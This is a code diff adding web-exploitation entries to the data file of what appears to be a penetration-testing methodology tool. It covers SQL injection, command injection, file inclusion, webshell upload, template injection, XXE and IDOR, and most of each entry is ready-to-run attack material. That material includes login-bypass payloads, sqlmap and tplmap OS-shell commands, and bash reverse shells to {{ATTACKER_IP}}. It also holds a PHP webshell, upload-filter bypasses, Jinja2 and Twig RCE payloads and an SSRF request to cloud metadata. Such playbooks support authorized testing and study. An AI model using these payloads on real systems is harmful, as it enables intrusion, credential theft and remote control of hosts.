@@ -775,6 +775,425 @@ export const METHODOLOGY_PHASES: MethodologyPhase[] = [
           },
         ],
       },
+      {
+        id: 'foothold-web-injection',
+        phaseId: 'phase-03-foothold',
+        title: 'Web Injection to Shell (SQLi / Command Injection)',
+        description: 'Abuse unsanitised input in SQL queries and OS calls to bypass auth, dump credentials, or execute commands on the web host.',
+        items: [
+          {
+            id: 'foothold-web-sqli',
+            phaseId: 'phase-03-foothold',
+            categoryId: 'foothold-web-injection',
+            title: 'SQL Injection: Auth Bypass, Dump & RCE',
+            purpose: 'Confirm injectable parameters, bypass login forms, extract credential tables, and (on supported stacks) pivot to OS command execution.',
+            priority: 'high',
+            prerequisites: ['Web application with form fields, URL parameters, or JSON bodies reachable'],
+            conditions: {
+              requiresPorts: [80, 443, 8080, 8443, 8000, 8888],
+              requiresServices: ['http', 'https', 'http-proxy', 'http-alt'],
+            },
+            relationships: [
+              { type: 'requires', targetItemId: 'perhost-http-tech', description: 'Needs mapped endpoints and parameters first' },
+              { type: 'reveals', findingType: 'valid-credential', description: 'Dumped password/hash tables often yield reusable creds' },
+            ],
+            tools: ['sqlmap', 'curl', 'burpsuite', 'ghauri'],
+            commands: [
+              {
+                title: 'Manual Boolean / Error Probe',
+                command: "curl -s \"http://{{TARGET}}/item?id=1'\" ; curl -s \"http://{{TARGET}}/item?id=1'--+-\"",
+                description: "A broken response on a lone quote and a normal one on '-- - strongly suggests injection.",
+              },
+              {
+                title: 'Login Form Auth Bypass Payloads',
+                command: "# username field:  ' OR 1=1-- -   |   admin'-- -   |   ') OR ('1'='1",
+                description: 'Classic tautology payloads to bypass authentication on vulnerable login forms.',
+              },
+              {
+                title: 'sqlmap Automated Enumeration',
+                command: "sqlmap -u 'http://{{TARGET}}/item?id=1' --batch --dbs --threads=4",
+                description: 'Fingerprint the DBMS and list databases; add --tables --dump to extract user/credential tables.',
+              },
+              {
+                title: 'sqlmap to OS Shell (stacked queries / xp_cmdshell / INTO OUTFILE)',
+                command: "sqlmap -u 'http://{{TARGET}}/item?id=1' --batch --os-shell",
+                description: 'Attempt direct OS command execution where the DBMS and privileges allow (MSSQL xp_cmdshell, MySQL FILE priv, PostgreSQL).',
+              },
+            ],
+            whatToLookFor: [
+              'SQL errors, differing content length on true/false conditions, or time delays on SLEEP() payloads',
+              'Dumped users/passwords/hashes tables → feed to the Loot Locker and crack offline',
+              'FILE/write privileges (MySQL INTO OUTFILE, MSSQL xp_cmdshell) enabling webshell drop or RCE',
+            ],
+            possibleFindings: [
+              { id: 'f-sqli-vuln', title: 'SQL Injection Confirmed', type: 'sqli-vuln' },
+              { id: 'f-sqli-creds', title: 'Credentials Dumped via SQLi', type: 'valid-credential' },
+              { id: 'f-web-rce', title: 'Web RCE / OS Shell Achieved', type: 'web-rce' },
+            ],
+            nextSteps: [
+              {
+                title: 'Hunt & Validate Dumped Credentials',
+                targetItemId: 'cred-mgmt-validate',
+                reason: 'Reuse dumped DB credentials against SMB, SSH, WinRM, and other portals',
+              },
+              {
+                title: 'Triage the New Shell',
+                targetPhaseId: 'phase-07-win-foothold',
+                reason: 'Stabilise the shell and enumerate the host once OS execution is achieved',
+              },
+            ],
+          },
+          {
+            id: 'foothold-web-cmdi',
+            phaseId: 'phase-03-foothold',
+            categoryId: 'foothold-web-injection',
+            title: 'OS Command Injection',
+            purpose: 'Inject shell metacharacters into parameters passed to system calls (ping, DNS lookup, file conversion, export features) to run arbitrary commands.',
+            priority: 'high',
+            prerequisites: ['Feature that likely shells out (network tools, file processing, export/convert, admin utilities)'],
+            conditions: {
+              requiresPorts: [80, 443, 8080, 8443, 8000, 8888],
+              requiresServices: ['http', 'https', 'http-proxy', 'http-alt'],
+            },
+            tools: ['curl', 'burpsuite', 'commix'],
+            commands: [
+              {
+                title: 'Injection Separators to Try',
+                command: "# ;id   |   | id   |   || id   |   & id   |   `id`   |   $(id)   |   %0aid (newline)",
+                description: 'Append these to a parameter value; a successful uid=/gid= in the response confirms execution.',
+              },
+              {
+                title: 'Blind OOB / Time-Based Confirmation',
+                command: "curl -s \"http://{{TARGET}}/ping?host=127.0.0.1%3B%20sleep%205\"",
+                description: 'If the response is delayed ~5s, command execution is blind but present. Swap sleep for a curl/nslookup to your box for OOB proof.',
+              },
+              {
+                title: 'commix Automated Exploitation',
+                command: "commix --url='http://{{TARGET}}/ping?host=127.0.0.1' -p host --os-cmd='id'",
+                description: 'Automatically detect and exploit command injection, then drop to an interactive pseudo-shell.',
+              },
+              {
+                title: 'Spawn Reverse Shell',
+                command: "# payload:  ;bash -c 'bash -i >& /dev/tcp/{{ATTACKER_IP}}/443 0>&1'   (URL-encode before sending)",
+                description: 'Catch with nc -lvnp 443 on your attacking host once execution is confirmed.',
+              },
+            ],
+            whatToLookFor: [
+              'Command output (uid=, directory listings) reflected in the HTTP response',
+              'Timing delays or OOB DNS/HTTP callbacks for blind injection',
+              'The service account context (www-data, apache, IIS APPPOOL) you land as',
+            ],
+            possibleFindings: [
+              { id: 'f-cmdi-vuln', title: 'Command Injection Confirmed', type: 'cmd-injection' },
+              { id: 'f-cmdi-rce', title: 'Web RCE / Reverse Shell', type: 'web-rce' },
+              { id: 'f-cmdi-shell', title: 'Interactive Shell Established', type: 'shell-obtained' },
+            ],
+            nextSteps: [
+              {
+                title: 'Triage the Foothold Shell',
+                targetPhaseId: 'phase-07-win-foothold',
+                reason: 'Stabilise shell, check privileges, and begin local enumeration',
+              },
+              {
+                title: 'Hunt Credentials on the Host',
+                targetItemId: 'cred-attack-hunting',
+                reason: 'Search config files and history for reusable secrets',
+              },
+            ],
+          },
+        ],
+      },
+      {
+        id: 'foothold-web-fileaccess',
+        phaseId: 'phase-03-foothold',
+        title: 'File Inclusion & Upload to Webshell',
+        description: 'Turn file-read and file-write primitives (LFI/RFI, arbitrary upload) into code execution on the web server.',
+        items: [
+          {
+            id: 'foothold-web-lfi',
+            phaseId: 'phase-03-foothold',
+            categoryId: 'foothold-web-fileaccess',
+            title: 'Local File Inclusion → RCE',
+            purpose: 'Read sensitive files through include()/path parameters, then escalate to code execution via log poisoning, PHP wrappers, or session files.',
+            priority: 'high',
+            prerequisites: ['A parameter that loads a file/page/template (page=, file=, lang=, template=, view=)'],
+            conditions: {
+              requiresPorts: [80, 443, 8080, 8443, 8000, 8888],
+              requiresServices: ['http', 'https', 'http-proxy', 'http-alt'],
+            },
+            tools: ['curl', 'ffuf', 'burpsuite', 'liffy'],
+            commands: [
+              {
+                title: 'Baseline File Read',
+                command: "curl -s 'http://{{TARGET}}/?page=../../../../etc/passwd' ; curl -s 'http://{{TARGET}}/?page=....//....//....//etc/passwd'",
+                description: 'Confirm traversal; try nested ....// to defeat naive ../ stripping. On Windows target C:\\Windows\\win.ini.',
+              },
+              {
+                title: 'PHP Wrapper Source Disclosure',
+                command: "curl -s 'http://{{TARGET}}/?page=php://filter/convert.base64-encode/resource=index.php' | base64 -d",
+                description: 'Exfiltrate PHP source (DB creds, hidden endpoints) without executing it.',
+              },
+              {
+                title: 'LFI to RCE via data:// or Log Poisoning',
+                command: "curl -s 'http://{{TARGET}}/?page=data://text/plain,<?php system($_GET[c]);?>&c=id'",
+                description: 'If allow_url_include is on, data:// runs inline PHP. Otherwise poison /var/log/apache2/access.log via a crafted User-Agent and include it.',
+              },
+              {
+                title: 'FUZZ for Includable Files',
+                command: "ffuf -u 'http://{{TARGET}}/?page=FUZZ' -w /usr/share/seclists/Fuzzing/LFI/LFI-Jhaddix.txt -fs 0",
+                description: 'Spray a curated LFI payload list to find working traversal and wrapper combinations.',
+              },
+            ],
+            whatToLookFor: [
+              'Contents of /etc/passwd, web.config, or application source in the response',
+              'Writable/readable log files, PHP session paths, or /proc/self/environ for poisoning',
+              'allow_url_include / allow_url_fopen enabling data:// and RFI',
+            ],
+            possibleFindings: [
+              { id: 'f-lfi-vuln', title: 'Local File Inclusion Confirmed', type: 'lfi-vuln' },
+              { id: 'f-lfi-source', title: 'Source / Config Disclosed', type: 'valid-credential' },
+              { id: 'f-lfi-rce', title: 'LFI Escalated to RCE', type: 'web-rce' },
+            ],
+            nextSteps: [
+              {
+                title: 'Harvest Disclosed Credentials',
+                targetItemId: 'cred-mgmt-validate',
+                reason: 'Reuse DB/app credentials recovered from source or config files',
+              },
+              {
+                title: 'Triage the Shell',
+                targetPhaseId: 'phase-07-win-foothold',
+                reason: 'Begin host enumeration once code execution is achieved',
+              },
+            ],
+          },
+          {
+            id: 'foothold-web-upload',
+            phaseId: 'phase-03-foothold',
+            categoryId: 'foothold-web-fileaccess',
+            title: 'Arbitrary File Upload → Webshell',
+            purpose: 'Bypass upload filters to plant a server-side script (webshell) and obtain command execution in the web root.',
+            priority: 'high',
+            prerequisites: ['An upload feature (avatar, document, import, attachment) with a reachable storage path'],
+            conditions: {
+              requiresPorts: [80, 443, 8080, 8443, 8000, 8888],
+              requiresServices: ['http', 'https', 'http-proxy', 'http-alt'],
+            },
+            tools: ['curl', 'burpsuite', 'weevely'],
+            commands: [
+              {
+                title: 'Generate a Webshell',
+                command: "echo '<?php system($_GET[\"c\"]); ?>' > shell.php   # or: weevely generate <pass> shell.php",
+                description: 'Minimal PHP webshell; use .phtml/.php5/.phar or language-appropriate (.aspx, .jsp) depending on the stack.',
+              },
+              {
+                title: 'Common Filter Bypasses',
+                command: "# shell.php.jpg | shell.pHp | shell.php%00.jpg | double ext | magic bytes GIF89a; | Content-Type: image/png",
+                description: 'Rotate extension, case, null-byte, double-extension, magic-byte, and MIME tricks against the validator.',
+              },
+              {
+                title: 'Trigger & Execute',
+                command: "curl -s 'http://{{TARGET}}/uploads/shell.php?c=id'",
+                description: 'Locate the upload path (often /uploads, /files, /images) then call the shell with a command.',
+              },
+              {
+                title: 'Upgrade to Reverse Shell',
+                command: "curl -s 'http://{{TARGET}}/uploads/shell.php' --data-urlencode 'c=bash -c \"bash -i >& /dev/tcp/{{ATTACKER_IP}}/443 0>&1\"'",
+                description: 'Catch with nc -lvnp 443 to move from command execution to an interactive shell.',
+              },
+            ],
+            whatToLookFor: [
+              'HTTP 200 and a predictable storage URL for the uploaded file',
+              'Which checks are enforced (extension, MIME, magic bytes, size) and which can be bypassed',
+              'Alternate executable extensions the web server maps (.phtml, .phar, .asp, .aspx, .jsp)',
+            ],
+            possibleFindings: [
+              { id: 'f-upload-vuln', title: 'Unrestricted File Upload', type: 'file-upload-vuln' },
+              { id: 'f-webshell', title: 'Webshell Deployed', type: 'webshell-uploaded' },
+              { id: 'f-upload-rce', title: 'Web RCE via Upload', type: 'web-rce' },
+            ],
+            nextSteps: [
+              {
+                title: 'Triage the Web Shell',
+                targetPhaseId: 'phase-07-win-foothold',
+                reason: 'Stabilise and enumerate the host from the planted shell',
+              },
+              {
+                title: 'Hunt Credentials on the Host',
+                targetItemId: 'cred-attack-hunting',
+                reason: 'Search application config and OS for reusable secrets',
+              },
+            ],
+          },
+        ],
+      },
+      {
+        id: 'foothold-web-template-xml',
+        phaseId: 'phase-03-foothold',
+        title: 'Template & XML Injection (SSTI / XXE)',
+        description: 'Exploit server-side template rendering and XML parsers for code execution, file read, and SSRF.',
+        items: [
+          {
+            id: 'foothold-web-ssti',
+            phaseId: 'phase-03-foothold',
+            categoryId: 'foothold-web-template-xml',
+            title: 'Server-Side Template Injection → RCE',
+            purpose: 'Detect when user input is rendered by a template engine (Jinja2, Twig, Freemarker, Velocity) and escalate to command execution.',
+            priority: 'high',
+            prerequisites: ['Input reflected into a rendered page (profile names, search, email templates, error pages)'],
+            conditions: {
+              requiresPorts: [80, 443, 8080, 8443, 8000, 8888],
+              requiresServices: ['http', 'https', 'http-proxy', 'http-alt'],
+            },
+            tools: ['curl', 'burpsuite', 'tplmap'],
+            commands: [
+              {
+                title: 'Polyglot Detection Probe',
+                command: "# submit:  ${{7*7}}  and  {{7*7}}  and  <%= 7*7 %>  and  #{7*7}",
+                description: 'A reflected 49 indicates template evaluation; which payload fires identifies the engine.',
+              },
+              {
+                title: 'Jinja2 (Python) RCE',
+                command: "{{ self.__init__.__globals__.__builtins__.__import__('os').popen('id').read() }}",
+                description: 'Classic Jinja2 sandbox escape to OS command execution.',
+              },
+              {
+                title: 'Twig (PHP) RCE',
+                command: "{{ ['id']|filter('system') }}",
+                description: 'Twig filter abuse to invoke system(). Freemarker: <#assign ex=\"freemarker.template.utility.Execute\"?new()>${ex(\"id\")}.',
+              },
+              {
+                title: 'tplmap Automated',
+                command: "tplmap -u 'http://{{TARGET}}/page?name=John' --os-shell",
+                description: 'Automatically fingerprint the engine and attempt an OS shell.',
+              },
+            ],
+            whatToLookFor: [
+              'Arithmetic payloads evaluated (7*7 → 49) rather than echoed literally',
+              'Which engine responds (dictates the exploit payload)',
+              'Command output returned inline, confirming RCE',
+            ],
+            possibleFindings: [
+              { id: 'f-ssti-vuln', title: 'SSTI Confirmed', type: 'ssti-vuln' },
+              { id: 'f-ssti-rce', title: 'Web RCE via SSTI', type: 'web-rce' },
+            ],
+            nextSteps: [
+              {
+                title: 'Triage the Shell',
+                targetPhaseId: 'phase-07-win-foothold',
+                reason: 'Enumerate the host once template RCE is achieved',
+              },
+            ],
+          },
+          {
+            id: 'foothold-web-xxe',
+            phaseId: 'phase-03-foothold',
+            categoryId: 'foothold-web-template-xml',
+            title: 'XML External Entity (XXE) → File Read / SSRF',
+            purpose: 'Abuse an XML parser that resolves external entities to read local files, reach internal services (SSRF), or exfiltrate data out-of-band.',
+            priority: 'medium',
+            prerequisites: ['An endpoint that accepts XML (SOAP, SAML, file import, API with Content-Type: application/xml)'],
+            conditions: {
+              requiresPorts: [80, 443, 8080, 8443, 8000, 8888],
+              requiresServices: ['http', 'https', 'http-proxy', 'http-alt'],
+            },
+            tools: ['curl', 'burpsuite'],
+            commands: [
+              {
+                title: 'Classic In-Band File Read',
+                command: "# body:\n# <?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY x SYSTEM \"file:///etc/passwd\">]><r>&x;</r>",
+                description: 'Define an external entity pointing at a local file and reference it where the response echoes the value.',
+              },
+              {
+                title: 'Send the Payload',
+                command: "curl -s -X POST 'http://{{TARGET}}/api/xml' -H 'Content-Type: application/xml' --data-binary @xxe.xml",
+                description: 'Submit the crafted XML; the targeted file content appears in the reflected element.',
+              },
+              {
+                title: 'SSRF to Internal Service',
+                command: "# <!ENTITY x SYSTEM \"http://127.0.0.1:8080/admin\">   or cloud metadata http://169.254.169.254/latest/meta-data/",
+                description: 'Swap the file:// URI for an internal http:// target to pivot through the server.',
+              },
+              {
+                title: 'Blind OOB Exfiltration',
+                command: "# host an external DTD on your box, reference it to leak file contents via a parameterised entity to your server",
+                description: 'Use when the response is not reflected; the parser calls back to your DTD with the data.',
+              },
+            ],
+            whatToLookFor: [
+              'File contents (/etc/passwd, win.ini) reflected in the XML response',
+              'SSRF reachability of 127.0.0.1 services and cloud metadata endpoints',
+              'Out-of-band callbacks to your listener for blind cases',
+            ],
+            possibleFindings: [
+              { id: 'f-xxe-vuln', title: 'XXE Confirmed', type: 'xxe-vuln' },
+              { id: 'f-xxe-source', title: 'Internal File / Config Disclosed', type: 'valid-credential' },
+            ],
+            nextSteps: [
+              {
+                title: 'Pivot via SSRF',
+                targetItemId: 'perhost-http-tech',
+                reason: 'Enumerate internal-only services exposed through the XXE/SSRF primitive',
+              },
+            ],
+          },
+        ],
+      },
+      {
+        id: 'foothold-web-authz',
+        phaseId: 'phase-03-foothold',
+        title: 'Access Control & Authorization Bypass',
+        description: 'Reach data and functionality the application should restrict — horizontal/vertical escalation without a memory-corruption bug.',
+        items: [
+          {
+            id: 'foothold-web-idor',
+            phaseId: 'phase-03-foothold',
+            categoryId: 'foothold-web-authz',
+            title: 'IDOR, Forced Browsing & Parameter Tampering',
+            purpose: 'Manipulate identifiers, roles, and hidden endpoints to access other users’ data or administrative functions.',
+            priority: 'medium',
+            prerequisites: ['Authenticated or semi-authenticated access, or object references in requests (id=, uuid, user=, role=)'],
+            conditions: {
+              requiresPorts: [80, 443, 8080, 8443, 8000, 8888],
+              requiresServices: ['http', 'https', 'http-proxy', 'http-alt'],
+            },
+            tools: ['burpsuite', 'curl', 'ffuf'],
+            commands: [
+              {
+                title: 'Horizontal IDOR Sweep',
+                command: "ffuf -u 'http://{{TARGET}}/api/invoice/FUZZ' -H 'Cookie: session={{SESSION}}' -w <(seq 1 500) -mc 200 -fr 'Not authorized'",
+                description: 'Enumerate object IDs you should not own; 200s for others’ records confirm IDOR.',
+              },
+              {
+                title: 'Vertical Escalation / Role Tamper',
+                command: "# change role=user→role=admin, isAdmin:false→true in body/JWT/cookie; or browse /admin, /manage, /api/admin directly",
+                description: 'Test whether privileged endpoints and parameters are enforced server-side.',
+              },
+              {
+                title: 'Forced Browsing to Hidden Functions',
+                command: "ffuf -u 'http://{{TARGET}}/FUZZ' -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt -H 'Cookie: session={{SESSION}}' -mc 200,302,403",
+                description: 'Discover admin/debug/dev endpoints that lack authorization checks.',
+              },
+            ],
+            whatToLookFor: [
+              'Other users’ records returned by incrementing/altering IDs or UUIDs',
+              'Admin functionality reachable by low-privilege users or direct URL',
+              'Client-side-only access control (hidden buttons, role flags) enforced nowhere else',
+            ],
+            possibleFindings: [
+              { id: 'f-idor-vuln', title: 'Broken Access Control (IDOR)', type: 'idor-vuln' },
+              { id: 'f-authz-admin', title: 'Privileged Function Reached', type: 'web-admin-portal' },
+            ],
+            nextSteps: [
+              {
+                title: 'Chain to Account Takeover or Data Export',
+                targetItemId: 'cred-mgmt-validate',
+                reason: 'Harvest other users’ credentials/tokens exposed via broken access control',
+              },
+            ],
+          },
+        ],
+      },
     ],
   },
 
